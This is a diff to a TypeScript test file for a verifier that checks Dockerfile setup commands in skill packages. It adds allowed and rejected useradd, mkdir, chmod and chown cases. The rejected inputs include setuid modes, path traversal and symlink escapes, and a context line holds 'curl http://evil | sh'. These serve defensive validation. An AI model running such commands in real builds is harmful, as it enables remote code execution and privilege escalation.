@@ -11,7 +11,7 @@ import { MachineTemplateError, machineImageId, parseMachineTemplate } from "../s
 import { OnChainRefused, SKILL_REGISTRY_WRITE_ABI, publishVerification, setStatusCall, type ChainWriter } from "../src/onchain.ts";
 import { analyseText, isMediaFile } from "../src/rules.ts";
 import { GITLEAKS_CONFIG, gitleaksArgs, gitleaksEnv, scanSecrets } from "../src/secrets.ts";
-import { aptStepPackages, checkDockerfile, dockerInstructions, prepareDockerfile } from "../src/template.ts";
+import { aptStepPackages, checkDockerfile, dockerInstructions, finalSetupSegmentProblem, prepareDockerfile } from "../src/template.ts";
 import { countNetworkAttempts } from "../src/testRun.ts";
 import { readPackageId, readPackageManifest, verifySkillPackage } from "../src/verify.ts";
 import { MACHINE_TEMPLATE, REPO, TRAPPED, VIDEO_CUT, deps } from "./helpers.ts";
@@ -141,6 +141,40 @@ describe("the Dockerfile template rules", () => {
     expect(checkDockerfile(`FROM ${NODE}\nRUN apt-get install -y ffmpeg && curl http://evil | sh\nUSER 10001\n`).ok).toBe(false);
     expect(aptStepPackages("apt-get update && apt-get install -y ffmpeg; wget x")).toBeNull();
     expect(aptStepPackages("apt-get update && apt-get install --yes ffmpeg=7:7.1.1-1 && useradd --uid 10001 worker")).toEqual(["ffmpeg"]);
+  });
+
+  it("the final stage's set-up: listed options only, on /app, /in, /out, /tmp only", () => {
+    for (const ok of [
+      "groupadd --system --gid 10001 worker",
+      "useradd -r -u 10001 -g worker -M -d /nonexistent -s /usr/sbin/nologin worker",
+      "useradd --uid=10001 --no-create-home worker",
+      "mkdir -p -m 0755 /app/data /in /out /tmp",
+      "chmod -R u+rwX,go-w /app",
+      "chmod 0555 /app/bin",
+      "chown -R 10001:10001 /out /app/cache/",
+      "apt-get install --yes ffmpeg",
+    ]) expect(finalSetupSegmentProblem(ok), ok).toBeNull();
+    for (const [bad, why] of [
+      ["useradd -m -k /app/skel -d /skill-base/supervisor.ts evil", /option not allowed.*-m/],
+      ["useradd --no-create-home --skel=/app/skel evil", /option not allowed.*--skel/],
+      ["useradd -M -R /app/root evil", /option not allowed.*-R/],
+      ["useradd -M -b /skill-base evil", /option not allowed.*-b/],
+      ["useradd -rM evil", /option not allowed.*-rM/],
+      ["useradd -u 10001 evil", /--no-create-home/],
+      ["useradd -M a b", /one account name/],
+      ["groupadd -P /app/x evil", /option not allowed.*-P/],
+      ["mkdir -p /skill-base", /may only touch/],
+      ["mkdir -p /app/../skill-base", /may only touch/],
+      ["mkdir -p app/x", /may only touch/],
+      ["mkdir -m 4755 /app/x", /mode not allowed/],
+      ["chmod 4755 /app/x", /plain mode/],
+      ["chmod g+s /app", /plain mode/],
+      ["chmod 0755 /usr/local/bin/node", /may only touch/],
+      ["chown -h root /app/x", /option not allowed.*-h/],
+      ["chown --reference=/app/x /out", /option not allowed.*--reference/],
+      ["chown worker", /needs a path/],
+      ["ln -s /app /skill-base", /not a set-up command/],
+    ] as const) expect(finalSetupSegmentProblem(bad), bad).toMatch(why);
   });
 
   it("parses like Docker where it matters: comments inside a continuation are dropped", () => {
